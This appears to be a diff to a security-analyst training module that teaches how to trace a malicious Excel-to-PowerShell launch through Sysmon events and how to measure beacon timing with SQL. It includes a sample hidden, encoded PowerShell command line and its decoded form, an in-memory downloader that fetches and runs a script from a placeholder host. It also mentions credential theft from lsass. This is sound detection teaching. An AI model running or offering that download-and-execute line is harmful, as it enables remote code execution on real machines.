@@ -49,6 +49,19 @@ The one idea to hold: **Security events tell you an account logged on; Sysmon te
 | 12 / 13 | Registry key created / value set | persistence such as Run keys |
 | 22 | DNS query | QueryName and the Image that asked |
 
+A single event 1 carries the whole launch in its fields:
+
+```json
+{"TimeCreated":"2027-05-14T10:41:07Z","EventID":1,
+ "Image":"C:\\Windows\\System32\\cmd.exe",
+ "CommandLine":"cmd /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4A...",
+ "ParentImage":"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+ "ParentCommandLine":"\"EXCEL.EXE\" \"C:\\Users\\ama\\Downloads\\invoice-4471.xlsm\"",
+ "User":"KFL\\ama","ProcessGuid":"{a1b2c3d4-...}","ParentProcessGuid":"{9f8e7d6c-...}"}
+```
+
+`ParentImage` is Excel, `Image` is cmd, and the `CommandLine` already shows the encoded payload — one event, and you know a spreadsheet just launched a hidden PowerShell.
+
 ### The GUID is the thread that holds the tree together
 
 `ProcessGuid` identifies one process for all time; `ParentProcessGuid` points at its creator. Join children to parents on these, never on PID — PIDs are recycled and will stitch together processes that have nothing to do with each other.
@@ -79,7 +92,15 @@ python3 -c "import base64,sys; print(base64.b64decode(sys.argv[1]).decode('utf-1
 Wanjiru follows the ProcessGuid chains on the laptop after 10:41:
 
 1. **Event 1** — `EXCEL.EXE` → `cmd.exe /c powershell -nop -w hidden -enc SQBFAFgA...`.
-2. She decodes the base64 (UTF-16LE): `IEX (New-Object Net.WebClient).DownloadString('http://cdn-invoices.example/a.ps1')` — download and run a script in memory.
+2. She decodes the base64 (UTF-16LE) and reads what it really does:
+
+```console
+$ python3 -c "import base64,sys; print(base64.b64decode(sys.argv[1]).decode('utf-16-le'))" \
+    'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...'
+IEX (New-Object Net.WebClient).DownloadString('http://cdn-invoices.example/a.ps1')
+```
+
+`IEX` (Invoke-Expression) runs whatever it downloads — an in-memory downloader, nothing written to disk yet.
 3. **Event 22** then **event 3** — powershell resolves `cdn-invoices.example`, then connects to `203.0.113.88:80`.
 4. **Event 11** — `C:\Users\ama\AppData\Roaming\syncsvc.exe` created; **event 13** — a Run key value `SyncService` set to that path (persistence).
 5. **Event 1** then **event 3 every ~60 s** — `syncsvc.exe` starts and beacons to `203.0.113.88:443`.
@@ -118,7 +139,20 @@ WHERE EventID = 1 AND ParentImage ILIKE '%\EXCEL.EXE' ESCAPE '\'
 
 Modern intrusions increasingly avoid writing a malware file at all — **fileless** techniques run everything in memory (`IEX ... DownloadString`), so event 1's command line and event 3's connection may be the only evidence. That is also why **event 10 (ProcessAccess to lsass.exe)** matters: stealing credentials from memory with a tool like Mimikatz shows up as a handle to `lsass.exe` with suspicious access rights, even when nothing is written to disk. And **PowerShell script-block logging (event 4104)** records the decoded script Windows actually compiled, which can catch what an attacker obfuscated to dodge the command line.
 
-Sysmon is free and widely deployed alongside commercial EDR precisely because its event IDs are the shared vocabulary of public detection rules — you will write detections against these exact fields in Module S3 with Sigma.
+The beacon in step 5 is not just "some connections" — it is *regular* ones, and event 3 lets you measure that regularity directly (the same interval maths you will use on network data in Section S2):
+
+```sql
+WITH x AS (
+  SELECT Image, DestinationIp, TimeCreated::TIMESTAMP AS t,
+    epoch(TimeCreated::TIMESTAMP)
+      - epoch(lag(TimeCreated::TIMESTAMP) OVER (PARTITION BY Image, DestinationIp ORDER BY TimeCreated)) AS gap
+  FROM read_json_auto('SOC/S1/m2/accra-laptop-sysmon.jsonl') WHERE EventID = 3)
+SELECT Image, DestinationIp, count(*) AS conns, median(gap) AS median_s,
+       round(stddev_pop(gap) / avg(gap), 3) AS cv
+FROM x WHERE gap IS NOT NULL GROUP BY Image, DestinationIp ORDER BY cv;
+```
+
+`syncsvc.exe` to `203.0.113.88` comes back with a median near 60 seconds and a coefficient of variation near zero — a metronome, not a human. Sysmon is free and widely deployed alongside commercial EDR precisely because its event IDs are the shared vocabulary of public detection rules — you will write detections against these exact fields in Module S3 with Sigma.
 
 **Think it through:** the tree shows `EXCEL.EXE → powershell (encoded) → (nothing)`. No event 3, no event 11, no event 13 follow. Does that mean the attack failed? *(Not necessarily — check the Sysmon config. If event 3 is excluded for powershell.exe, a successful beacon would be invisible; the absence of evidence here may be a blind spot, not a clean result. Corroborate with firewall or proxy logs.)*
 
